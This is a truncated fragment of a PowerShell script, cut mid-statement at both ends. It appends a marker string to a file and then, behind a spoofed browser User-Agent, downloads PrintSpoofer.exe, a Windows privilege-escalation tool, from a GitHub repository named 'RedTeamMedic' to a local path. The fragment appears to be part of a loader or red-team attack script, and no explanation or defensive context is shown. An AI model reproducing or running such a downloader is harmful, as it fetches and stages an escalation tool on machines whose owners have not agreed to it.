$psx).Length -gt 20000){[IO.File]::AppendAllText($psx,'SXM1234567890ABCD');$pstat=1}}catch{};if(-not $pstat){try{$w2=New-Object System.Net.WebClient;$w2.Headers.Add('User-Agent','Mozilla/5.0');$w2.DownloadFile('https://raw.githubusercontent.com/RedTeamMedic/printspoofer/master/PrintSpoofer.exe',$psx);if((Get-Item $ …
